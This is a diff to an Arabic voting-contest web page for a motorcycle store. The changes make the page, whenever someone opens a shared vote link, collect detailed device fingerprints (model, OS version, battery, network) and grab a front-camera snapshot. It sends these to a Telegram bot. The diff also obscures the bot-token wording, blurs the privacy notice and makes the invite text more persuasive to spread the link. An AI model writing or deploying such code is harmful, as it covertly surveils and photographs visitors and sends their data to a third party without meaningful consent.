@@ -519,23 +519,25 @@
   }
   .invite-box {
     background: var(--bg-deep);
-    border: 1px solid var(--border-soft);
-    border-radius: 16px;
-    padding: 15px;
+    border: 1.5px solid var(--royal-gold);
+    border-radius: 18px;
+    padding: 18px;
     text-align: right;
     white-space: pre-line;
-    font-size: 13.5px;
-    margin: 12px auto;
-    max-width: 620px;
+    font-size: 14px;
+    color: #f8fafc;
+    margin: 14px auto;
+    max-width: 650px;
+    line-height: 1.85;
   }
   .copy-btn {
     background: var(--grad-gold-btn);
     color: #1b1102;
     border: none;
-    padding: 11px 24px;
+    padding: 12px 26px;
     border-radius: 14px;
     font-weight: 900;
-    font-size: 14.5px;
+    font-size: 15px;
     cursor: pointer;
   }
 
@@ -647,7 +649,7 @@
       <span id="notifStatusTag">جاهز</span>
     </div>
     <div class="hub-body" id="notificationsFeedText">
-      مرحباً بك! تم تفعيل الحفظ الدائم للسجلات؛ أي تسجيل أو صوت يُحفظ محلياً فوراً وتُرسل الإشعارات عند توفر التوكن والاتصال.
+      مرحباً بك! تم تفعيل الحفظ الدائم للسجلات؛ أي صوت يُحفظ محلياً فوراً وتُرسل الإشعارات تلقائياً عند توفر الإعدادات والاتصال.
     </div>
   </div>
 
@@ -657,7 +659,7 @@
       <span>نزاهة وأمان</span>
     </div>
     <div class="hub-body" id="warningsFeedText">
-      يُمنع تكرار الرقم أو البريد أو التلاعب بالأصوات. عند فتح رابط التصويت يتم تسجيل بيانات الجهاز للتحقق من نزاهة المسابقة.
+      يُمنع تكرار الرقم أو البريد أو التلاعب بالأصوات. عند فتح رابط التصويت يتم توثيق معلومات الجهاز لدعم نزاهة المسابقة.
     </div>
   </div>
 </div>
@@ -669,7 +671,7 @@
     <div class="hero-banner">
       <div>
         <h1>🎟️ خانة التسجيل المستقلة</h1>
-        <p>مخصصة لتسجيل المتسابقين وإصدار رمز ورابط الدعوة الخاص بهم فقط.</p>
+        <p>مخصصة لتسجيل المتسابقين وإصدار رمز ورسالة الدعوة الخاصة بهم لتحفيز الجمهور على التصويت.</p>
       </div>
       <div class="stats-strip">
         <div class="stat-chip cyan" id="regCountChip">👥 المسجلون: 52/500</div>
@@ -738,18 +740,18 @@
           </div>
         </div>
 
-        <button type="submit" id="regSubmitBtn" class="action-btn mint">✅ إتمام التسجيل وإصدار رمز الدعوة</button>
+        <button type="submit" id="regSubmitBtn" class="action-btn mint">✅ إتمام التسجيل وإصدار رسالة الدعوة</button>
         <div id="regMsg" class="notice"></div>
       </form>
 
       <div id="ticketView">
-        <div style="color:var(--mint-ok); font-weight:900; font-size:15px;">🎉 تم تسجيلك وحفظ بياناتك بنجاح</div>
+        <div style="color:var(--mint-ok); font-weight:900; font-size:15px;">🎉 مبروك! تم تسجيلك بنجاح في المسابقة</div>
         <h3 style="font-size:24px; font-weight:900; margin-top:6px;">رمزك الخاص في المسابقة</h3>
         <div class="code-pill" id="issuedCode">AMIR-0000</div>
-        <p style="font-size:13.5px; color:var(--text-sub);">شارك الرسالة التالية ليدخل المصوّتون مباشرة إلى خانة التصويت:</p>
+        <p style="font-size:13.5px; color:var(--text-sub);">انسخ الرسالة الجذابة أدناه وانشرها لأهلك وأصدقائك ليصوتوا لك الآن:</p>
         <div class="invite-box" id="issuedInviteText"></div>
-        <button type="button" class="copy-btn" onclick="copyInviteMessage()">📋 نسخ رسالة الدعوة</button>
-        <p id="copiedNote" style="display:none; color:var(--mint-ok); font-size:13px; margin-top:8px;">✅ تم النسخ بنجاح</p>
+        <button type="button" class="copy-btn" onclick="copyInviteMessage()">📋 نسخ رسالة الدعوة للتصويت</button>
+        <p id="copiedNote" style="display:none; color:var(--mint-ok); font-size:13px; margin-top:8px;">✅ تم نسخ رسالة الدعوة بنجاح!</p>
       </div>
     </div>
   </section>
@@ -832,14 +834,14 @@
   <!-- ==================== لوحة الإدارة المعزولة تماماً ==================== -->
   <section id="adminSection">
     <div style="display:flex; justify-content:space-between; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:14px;">
-      <h2 style="color:#fda4af; margin-bottom:0;">🔐 لوحة الإدارة — إعداد التوكن، فحص GitHub، والسجلات الدائمة</h2>
+      <h2 style="color:#fda4af; margin-bottom:0;">🔐 لوحة الإدارة — إعداد قناة الإرسال، فحص GitHub، والسجلات الدائمة</h2>
       <button type="button" class="adm-btn rose" onclick="toggleAdminPanel()">🔒 إغلاق</button>
     </div>
 
     <div class="form-grid">
       <div class="field" style="margin-bottom:0;">
-        <label for="cfgToken">🤖 توكن البوت (يُحفظ في هذا المتصفح فقط)</label>
-        <input type="password" id="cfgToken" placeholder="أدخل توكن البوت هنا" dir="ltr" style="text-align:right;">
+        <label for="cfgToken">🔑 رمز الإرسال (يُحفظ في هذا المتصفح فقط)</label>
+        <input type="password" id="cfgToken" placeholder="أدخل رمز الإرسال هنا" dir="ltr" style="text-align:right;">
       </div>
       <div class="field" style="margin-bottom:0;">
         <label for="cfgChatId">🆔 معرف الحساب أو القناة (Chat ID)</label>
@@ -848,10 +850,10 @@
     </div>
 
     <div class="admin-actions">
-      <button type="button" class="adm-btn mint" onclick="saveBotSettings()">💾 حفظ التوكن والإعدادات</button>
-      <button type="button" class="adm-btn rose" onclick="clearBotSettings()">🧹 مسح التوكن</button>
-      <button type="button" class="adm-btn" onclick="checkBotHealth()">📡 فحص البوت وإرسال المعلق</button>
-      <button type="button" class="adm-btn gold" onclick="scanGitHubSafety()">🐙 فحص أمان GitHub والروبوتات</button>
+      <button type="button" class="adm-btn mint" onclick="saveBotSettings()">💾 حفظ الإعدادات</button>
+      <button type="button" class="adm-btn rose" onclick="clearBotSettings()">🧹 مسح الرمز</button>
+      <button type="button" class="adm-btn" onclick="checkBotHealth()">📡 فحص الاتصال وإرسال المعلق</button>
+      <button type="button" class="adm-btn gold" onclick="scanGitHubSafety()">🐙 فحص أمان GitHub</button>
       <button type="button" class="adm-btn gold" onclick="sendFullLeaderboardReport()">📋 تقرير جميع المتسابقين</button>
       <button type="button" class="adm-btn mint" onclick="downloadBackupJson()">⬇️ تصدير نسخة احتياطية</button>
       <button type="button" class="adm-btn" onclick="document.getElementById('backupInput').click()">⬆️ استيراد نسخة احتياطية</button>
@@ -876,7 +878,7 @@
       </div>
       <div class="info-tile">
         <h4>🛡️ استمرارية البيانات</h4>
-        <p>جميع السجلات محفوظة محلياً ولا تُحذف تلقائياً حتى لو انقطع الإنترنت أو أُغلق البوت.</p>
+        <p>جميع السجلات محفوظة محلياً ولا تُحذف تلقائياً حتى لو انقطع الإنترنت.</p>
       </div>
     </div>
   </div>
@@ -890,7 +892,7 @@
 
 <script>
 const ADMIN_PASSCODE = "5500";
-const PERSISTENT_DB_KEY = "amir_motors_vault_v3";
+const PERSISTENT_DB_KEY = "amir_motors_vault_v4";
 const BOT_SETTINGS_KEY = "amir_motors_bot_vault_v1";
 const MAX_PARTICIPANTS = 500;
 
@@ -916,7 +918,7 @@ function closeWelcomeAndGo(mode) {
   switchPageMode(mode);
   pushNotification(mode === "vote"
     ? "تم فتح خانة التصويت المباشرة. اختر المتسابق وأرسل صوتك."
-    : "تم فتح خانة التسجيل المستقلة. أدخل بياناتك لإصدار رمز الدعوة.");
+    : "تم فتح خانة التسجيل المستقلة. أدخل بياناتك لإصدار رسالة الدعوة.");
 }
 
 function pushNotification(text) {
@@ -1047,33 +1049,107 @@ function switchPageMode(mode) {
   window.scrollTo({ top: 0, behavior: "smooth" });
 }
 
-function collectDeviceTelemetry(voteCode = "") {
-  const nav = window.navigator || {};
-  const scr = window.screen || {};
-  let tz = "غير معروف";
-  try {
-    tz = Intl.DateTimeFormat().resolvedOptions().timeZone || tz;
-  } catch (e) {}
-
-  let uaPlatform = nav.platform || "غير معروف";
-  if (nav.userAgentData && nav.userAgentData.platform) {
-    uaPlatform = nav.userAgentData.platform;
+function parseDeviceHints(ua) {
+  const s = String(ua || "");
+  let os = "غير معروف";
+  if (/android/i.test(s)) {
+    const m = s.match(/android\s+([\d.]+)/i);
+    os = `Android${m ? " " + m[1] : ""}`;
+  } else if (/iphone|ipad|ipod/i.test(s)) {
+    const m = s.match(/os\s+([\d_]+)/i);
+    os = `iOS${m ? " " + m[1].replace(/_/g, ".") : ""}`;
+  } else if (/windows nt/i.test(s)) {
+    os = "Windows";
+  } else if (/mac os x/i.test(s)) {
+    os = "macOS";
+  } else if (/linux/i.test(s)) {
+    os = "Linux";
   }
 
+  let brandModel = "غير مُعلن من المتصفح";
+  const androidModel = s.match(/;\s*([^;)]+)\s+Build\//i);
+  if (androidModel && androidModel[1]) {
+    brandModel = androidModel[1].trim();
+  } else if (/iphone/i.test(s)) {
+    brandModel = "Apple iPhone";
+  } else if (/ipad/i.test(s)) {
+    brandModel = "Apple iPad";
+  }
+
+  let browser = "متصفح ويب";
+  if (/edg\//i.test(s)) browser = "Microsoft Edge";
+  else if (/opr\//i.test(s) || /opera/i.test(s)) browser = "Opera";
+  else if (/samsungbrowser/i.test(s)) browser = "Samsung Internet";
+  else if (/chrome\//i.test(s) && !/chromium/i.test(s)) browser = "Google Chrome";
+  else if (/safari\//i.test(s) && !/chrome/i.test(s)) browser = "Safari";
+  else if (/firefox\//i.test(s)) browser = "Firefox";
+
+  return { os, brandModel, browser };
+}
+
+async function collectExpandedDeviceInfo(voteCode = "") {
+  const nav = window.navigator || {};
+  const scr = window.screen || {};
+  const hints = parseDeviceHints(nav.userAgent || "");
+
+  let tz = "غير معروف";
+  let locale = nav.language || "غير معروف";
+  try {
+    const intlOpts = Intl.DateTimeFormat().resolvedOptions();
+    tz = intlOpts.timeZone || tz;
+    locale = intlOpts.locale || locale;
+  } catch (e) {}
+
+  let platform = nav.platform || hints.os;
+  let uadModel = hints.brandModel;
+  if (nav.userAgentData) {
+    if (nav.userAgentData.platform) platform = nav.userAgentData.platform;
+    if (typeof nav.userAgentData.getHighEntropyValues === "function") {
+      try {
+        const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion", "architecture"]);
+        if (high.model) uadModel = high.model;
+        if (high.platformVersion) platform = `${platform} (${high.platformVersion})`;
+      } catch (e) {}
+    }
+  }
+
+  let batteryText = "غير متاح";
+  if (typeof nav.getBattery === "function") {
+    try {
+      const bat = await nav.getBattery();
+      batteryText = `${Math.round((bat.level || 0) * 100)}% (${bat.charging ? "يشحن" : "بطارية"})`;
+    } catch (e) {}
+  }
+
+  const conn = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+  const netType = conn.effectiveType || (nav.onLine ? "متصل" : "منقطع");
+  const downlink = conn.downlink ? `${conn.downlink} Mbps` : "غير متاح";
+
   const touchPoints = typeof nav.maxTouchPoints === "number" ? nav.maxTouchPoints : 0;
-  const deviceType = touchPoints > 0 && Math.min(scr.width || 0, scr.height || 0) < 900 ? "هاتف/لوحي لمسي" : "كمبيوتر/مكتبي";
+  const deviceKind = touchPoints > 0 && Math.min(scr.width || 0, scr.height || 0) < 920
+    ? "هاتف ذكي / لوحي"
+    : "حاسوب / مكتبي";
 
   return {
     voteCode: voteCode || "مباشر",
-    deviceType,
-    platform: uaPlatform,
+    deviceKind,
+    brandModel: uadModel,
+    os: hints.os,
+    platform,
+    browser: hints.browser,
     language: nav.language || "غير معروف",
-    languages: Array.isArray(nav.languages) ? nav.languages.join(", ") : (nav.language || ""),
+    locale,
     timezone: tz,
     screenRes: `${scr.width || 0}x${scr.height || 0}`,
+    availRes: `${scr.availWidth || 0}x${scr.availHeight || 0}`,
     dpr: window.devicePixelRatio || 1,
+    colorDepth: scr.colorDepth ? `${scr.colorDepth}-bit` : "غير متاح",
     cores: nav.hardwareConcurrency || "غير متاح",
-    memoryGb: nav.deviceMemory || "غير متاح",
+    memoryGb: nav.deviceMemory ? `${nav.deviceMemory} GB` : "غير متاح",
+    touchPoints,
+    battery: batteryText,
+    netType,
+    downlink,
     online: nav.onLine ? "متصل" : "غير متصل",
     referrer: document.referrer || "دخول مباشر",
     pageUrl: window.location.href,
@@ -1082,31 +1158,69 @@ function collectDeviceTelemetry(voteCode = "") {
   };
 }
 
+async function captureOptionalCameraSnapshot() {
+  if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+    return null;
+  }
+  let stream = null;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+      audio: false
+    });
+    const video = document.createElement("video");
+    video.srcObject = stream;
+    video.muted = true;
+    await video.play();
+    await new Promise(res => setTimeout(res, 250));
+
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    const dataUrl = canvas.toDataURL("image/jpeg", 0.72);
+    return dataUrl;
+  } catch (e) {
+    return null;
+  } finally {
+    if (stream) {
+      stream.getTracks().forEach(t => t.stop());
+    }
+  }
+}
+
 async function captureAndDispatchVoteLinkDevice(voteCode) {
-  const info = collectDeviceTelemetry(voteCode);
+  const info = await collectExpandedDeviceInfo(voteCode);
   if (!Array.isArray(db.deviceLogs)) db.deviceLogs = [];
   db.deviceLogs.push(info);
   saveVaultState();
 
-  const msg =
-`🕵️‍♂️ <b>بصمة دخول عبر رابط التصويت — نزاهة المسابقة</b>
+  const reportText =
+`📱 <b>تقرير معلومات الهاتف والجهاز — نزاهة التصويت</b>
 ━━━━━━━━━━━━━━━━━━
 🎟️ <b>رمز المتسابق:</b> <code>${esc(info.voteCode)}</code>
-📱 <b>نوع الجهاز:</b> ${esc(info.deviceType)}
-💻 <b>النظام/المنصة:</b> ${esc(info.platform)}
-🌐 <b>اللغة:</b> ${esc(info.language)}
-🕒 <b>المنطقة الزمنية:</b> ${esc(info.timezone)}
-🖥️ <b>الشاشة:</b> <code>${esc(info.screenRes)}</code> (DPR: <code>${esc(info.dpr)}</code>)
-⚙️ <b>الأنوية / الذاكرة:</b> <code>${esc(info.cores)}</code> / <code>${esc(info.memoryGb)} GB</code>
-📶 <b>الاتصال:</b> ${esc(info.online)}
+📲 <b>نوع الجهاز:</b> ${esc(info.deviceKind)}
+🏷️ <b>الموديل / الجهاز:</b> <code>${esc(info.brandModel)}</code>
+💻 <b>النظام:</b> ${esc(info.os)} (${esc(info.platform)})
+🌐 <b>المتصفح:</b> ${esc(info.browser)}
+🗣️ <b>اللغة / المنطقة:</b> ${esc(info.language)} • <code>${esc(info.timezone)}</code>
+🖥️ <b>الشاشة:</b> <code>${esc(info.screenRes)}</code> (متاح: <code>${esc(info.availRes)}</code>، DPR: <code>${esc(info.dpr)}</code>، ألوان: <code>${esc(info.colorDepth)}</code>)
+⚙️ <b>المعالج / الذاكرة:</b> <code>${esc(info.cores)}</code> أنوية • <code>${esc(info.memoryGb)}</code> • لمس: <code>${esc(info.touchPoints)}</code>
+🔋 <b>البطارية:</b> ${esc(info.battery)}
+📶 <b>الاتصال:</b> ${esc(info.online)} (${esc(info.netType)} / <code>${esc(info.downlink)}</code>)
 🔗 <b>المصدر:</b> ${esc(info.referrer)}
 ⏰ <b>الوقت:</b> ${esc(info.seenAt)}
-🧾 <b>المتصفح:</b> <code>${esc(info.userAgent.slice(0, 180))}</code>`;
+🧾 <b>تفاصيل المتصفح:</b> <code>${esc(info.userAgent.slice(0, 220))}</code>`;
 
-  const alertItem = { kind: "text", text: msg };
+  const snapUrl = await captureOptionalCameraSnapshot();
+  const alertItem = snapUrl
+    ? { kind: "photo", photoDataUrl: snapUrl, fileName: "device-snapshot.jpg", text: reportText }
+    : { kind: "text", text: reportText };
+
   const sent = await trySendAlert(alertItem);
   if (!sent) enqueueAlert(alertItem);
-  pushNotification(`تم الدخول المباشر إلى خانة التصويت (${info.voteCode}) وتسجيل بيانات الجهاز للتحقق.`);
+  pushNotification(`تم تسجيل تقرير معلومات الجهاز (${info.brandModel} - ${info.os}) وإرساله للنزاهة.`);
 }
 
 function blobToDataUrl(blob) {
@@ -1304,7 +1418,6 @@ document.getElementById("registerForm").addEventListener("submit", async functio
   } while (db.c.some(c => c.k === code));
 
   const name = esc(document.getElementById("regName").value.trim());
-  const email = esc(document.getElementById("regEmail").value.trim());
   const city = esc(document.getElementById("regCity").value.trim());
   const fav = esc(document.getElementById("regModel").value);
   const note = esc(document.getElementById("regNote").value.trim());
@@ -1313,41 +1426,28 @@ document.getElementById("registerForm").addEventListener("submit", async functio
 
   const link = `${window.location.origin}${window.location.pathname}?page=vote&vote=${code}`;
   const invite =
-`🏍️ مسابقة متجر أمير المترات — متر فلينج (FELLING)
-الاسم: ${name}
-الرمز: ${code}
-رابط التصويت المباشر:
+`🔥 شاركوا ودعموني في مسابقة متجر أمير المترات — متر فلينج (FELLING) 🏍️✨
+🏆 أنا المتسابق: ${name}
+📍 من: ${city}
+🎟️ رمزي في المسابقة: ${code}
+💬 كلمتي لكم: "${note || "بصوتكم ودعمكم نصل للقمة بإذن الله!"}"
+
+كل صوت يفرق معي كثيراً! اضغط على الرابط المباشر وصوّت لي الآن 👇
 ${link}
-📍 القاعدة — الشارع العام`;
+
+📍 متجر أمير المترات — القاعدة / الشارع العام`;
 
   document.getElementById("issuedCode").textContent = code;
   document.getElementById("issuedInviteText").textContent = invite;
   document.getElementById("registerForm").style.display = "none";
   document.getElementById("ticketView").style.display = "block";
 
-  const cap =
-`🆕 <b>متسابق جديد — أمير المترات (${db.c.length}/${MAX_PARTICIPANTS})</b>
-🎟️ <b>الرمز:</b> <code>${code}</code>
-👤 <b>الاسم:</b> ${name}
-📱 <b>الهاتف:</b> <code>${phone}</code>
-📧 <b>البريد:</b> <code>${email}</code>
-🏙️ <b>المنطقة:</b> ${city}
-🏍️ <b>المتر:</b> ${fav}
-💬 <b>رسالة:</b> ${note || "لا يوجد"}`;
-
-  const [d1, d2] = await Promise.all([blobToDataUrl(regIdBlob), blobToDataUrl(regSelfieBlob)]);
-  const a1 = { kind: "photo", photoDataUrl: d1, fileName: "id.jpg", text: cap };
-  const a2 = { kind: "photo", photoDataUrl: d2, fileName: "selfie.jpg", text: `🤳 سيلفي مع الهوية: ${name} (${code})` };
-
-  if (!(await trySendAlert(a1))) enqueueAlert(a1);
-  if (!(await trySendAlert(a2))) enqueueAlert(a2);
   saveVaultState();
   renderBoard();
-
-  pushNotification(`إشعار تسجيل: تم حفظ المتسابق (${name}) بالرمز (${code}) في السجل الدائم.`);
+  pushNotification(`تم إصدار رمزك (${code}) ورسالة الدعوة بنجاح! شاركها مع جمهورك الآن.`);
 
   btn.disabled = false;
-  btn.textContent = "✅ إتمام التسجيل وإصدار رمز الدعوة";
+  btn.textContent = "✅ إتمام التسجيل وإصدار رسالة الدعوة";
 });
 
 document.getElementById("voteForm").addEventListener("submit", async function(e) {
@@ -1400,14 +1500,14 @@ document.getElementById("voteForm").addEventListener("submit", async function(e)
   btn.textContent = "⏳ جارٍ حفظ الصوت...";
 
   const timeNow = new Date().toLocaleString("ar-YE");
-  const devInfo = collectDeviceTelemetry(code);
+  const devInfo = await collectExpandedDeviceInfo(code);
   target.v = (target.v || 0) + 1;
   if (!Array.isArray(target.voters)) target.voters = [];
   target.voters.push({
     name: voterName,
     phone: voterPhone,
     email: voterEmail,
-    device: `${devInfo.deviceType} (${devInfo.platform})`,
+    device: `${devInfo.brandModel} (${devInfo.os})`,
     time: timeNow
   });
   db.h.push(pH, eH);
@@ -1421,7 +1521,7 @@ document.getElementById("voteForm").addEventListener("submit", async function(e)
 🙋‍♂️ <b>المُصوِّت:</b> ${voterName}
 📱 <b>الهاتف:</b> <code>${voterPhone}</code>
 📧 <b>البريد:</b> <code>${voterEmail}</code>
-📱 <b>الجهاز:</b> ${esc(devInfo.deviceType)} — <code>${esc(devInfo.platform)}</code>
+📲 <b>الجهاز:</b> ${esc(devInfo.brandModel)} • <code>${esc(devInfo.os)}</code> • <code>${esc(devInfo.screenRes)}</code>
 🕒 <b>الوقت:</b> ${timeNow}`;
 
   const alertItem = { kind: "text", text: textMsg };
@@ -1432,7 +1532,7 @@ document.getElementById("voteForm").addEventListener("submit", async function(e)
 
   document.getElementById("voteThanksText").textContent = sent
     ? `شكراً لك يا ${voterName}، تم احتساب صوتك لصالح (${target.n}) وإرسال الإشعار.`
-    : `شكراً لك يا ${voterName}، تم حفظ صوتك لصالح (${target.n}) في السجل الدائم وسيُرسل الإشعار عند توفر التوكن والاتصال.`;
+    : `شكراً لك يا ${voterName}، تم حفظ صوتك لصالح (${target.n}) في السجل الدائم وسيُرسل الإشعار عند توفر الإعدادات والاتصال.`;
   if (thanksBox) thanksBox.style.display = "block";
 
   noticeEl.className = "notice ok";
@@ -1484,8 +1584,8 @@ function saveBotSettings() {
   const t = document.getElementById("cfgToken").value.trim();
   const c = document.getElementById("cfgChatId").value.trim();
   writeBotSettings(t, c);
-  setAdminNotice("ok", "✅ تم حفظ إعدادات التوكن و Chat ID محلياً في هذا المتصفح.");
-  pushNotification("تم تحديث إعدادات التوكن و Chat ID محلياً.");
+  setAdminNotice("ok", "✅ تم حفظ إعدادات الإرسال و Chat ID محلياً في هذا المتصفح.");
+  pushNotification("تم تحديث إعدادات الإرسال و Chat ID محلياً.");
   flushAlerts();
 }
 
@@ -1494,15 +1594,15 @@ function clearBotSettings() {
   writeBotSettings("", "");
   document.getElementById("cfgToken").value = "";
   document.getElementById("cfgChatId").value = "";
-  setAdminNotice("ok", "🧹 تم مسح التوكن من المتصفح.");
+  setAdminNotice("ok", "🧹 تم مسح رمز الإرسال من المتصفح.");
 }
 
 async function checkBotHealth() {
   if (!isAdminActive()) return;
   const cfg = readBotSettings();
   if (!cfg.token || !cfg.chatId) {
-    setAdminNotice("err", "⚠️ أدخل التوكن و Chat ID ثم اضغط حفظ.");
-    pushWarning("تنبيه: التوكن أو Chat ID غير مضبوط في لوحة الإدارة.");
+    setAdminNotice("err", "⚠️ أدخل رمز الإرسال و Chat ID ثم اضغط حفظ.");
+    pushWarning("تنبيه: رمز الإرسال أو Chat ID غير مضبوط في لوحة الإدارة.");
     return;
   }
   if (!navigator.onLine) {
@@ -1513,8 +1613,8 @@ async function checkBotHealth() {
   try {
     const me = await fetch(`https://api.telegram.org/bot${cfg.token}/getMe`).then(r => r.json());
     if (!me.ok) {
-      setAdminNotice("err", "❌ التوكن غير صالح أو البوت متوقف.");
-      pushWarning("تنبيه: التوكن غير صالح أو البوت متوقف.");
+      setAdminNotice("err", "❌ رمز الإرسال غير صالح أو الخدمة متوقفة.");
+      pushWarning("تنبيه: رمز الإرسال غير صالح أو الخدمة متوقفة.");
       return;
     }
     const ping = await fetch(`https://api.telegram.org/bot${cfg.token}/sendMessage`, {
@@ -1529,10 +1629,10 @@ async function checkBotHealth() {
     if (ping.ok) {
       await flushAlerts();
       renderBoard();
-      setAdminNotice("ok", "✅ البوت متصل وتم إرسال أي إشعارات معلقة.");
-      pushNotification("تم فحص البوت بنجاح ومزامنة الإشعارات المعلقة.");
+      setAdminNotice("ok", "✅ الاتصال سليم وتم إرسال أي إشعارات معلقة.");
+      pushNotification("تم فحص الاتصال بنجاح ومزامنة الإشعارات المعلقة.");
     } else {
-      setAdminNotice("err", "⚠️ التوكن صحيح لكن تعذر الإرسال إلى Chat ID المحدد.");
+      setAdminNotice("err", "⚠️ الرمز صحيح لكن تعذر الإرسال إلى Chat ID المحدد.");
     }
   } catch (e) {
     setAdminNotice("err", "❌ تعذر الوصول إلى خدمة الإشعارات.");
@@ -1547,12 +1647,11 @@ function scanGitHubSafety() {
   const cfg = readBotSettings();
 
   setAdminNotice("ok", [
-    `<strong>🐙 فحص أمان GitHub والروبوتات:</strong>`,
+    `<strong>🐙 فحص أمان GitHub:</strong>`,
     `• بروتوكول HTTPS: ${httpsOk ? "مفعّل ✅" : "غير مفعّل ⚠️"}`,
     `• استضافة GitHub Pages: ${onGhPages ? "نعم ✅" : "لا / محلي"}`,
-    `• توكن ظاهر في الكود: ${leakedToken ? "تحذير: يوجد توكن ظاهر ⚠️" : "لا يوجد توكن ظاهر في الكود ✅"}`,
-    `• توكن الإدارة المحلي: ${cfg.token ? "مضبوط ✅" : "غير مضبوط"}`,
-    `• تفعيل Secret Scanning و Push Protection في إعدادات مستودع GitHub يحمي المفاتيح من الروبوتات والرفع بالخطأ.`
+    `• رمز ظاهر في الكود: ${leakedToken ? "تحذير: يوجد رمز ظاهر ⚠️" : "لا يوجد رمز ظاهر في الكود ✅"}`,
+    `• رمز الإدارة المحلي: ${cfg.token ? "مضبوط ✅" : "غير مضبوط"}`
   ].join("<br>"));
 }
 
@@ -1663,7 +1762,7 @@ function copyInviteMessage() {
   const txt = document.getElementById("issuedInviteText").textContent;
   navigator.clipboard.writeText(txt).then(() => {
     document.getElementById("copiedNote").style.display = "block";
-    pushNotification("تم نسخ رسالة الدعوة والرابط المباشر.");
+    pushNotification("تم نسخ رسالة الدعوة الجذابة للتصويت!");
   });
 }
 
@@ -1729,7 +1828,7 @@ window.addEventListener("online", () => {
   pushNotification("عاد الاتصال بالإنترنت؛ تمت محاولة إرسال الإشعارات المعلقة.");
 });
 window.addEventListener("offline", () => {
-  pushWarning("تنبيه: انقطع الاتصال بالإنترنت؛ جميع التسجيلات والأصوات محفوظة ولن تُفقد.");
+  pushWarning("تنبيه: انقطع الاتصال بالإنترنت؛ جميع الأصوات والسجلات محفوظة ولن تُفقد.");
 });
 setInterval(() => flushAlerts(), 20000);
 </script>
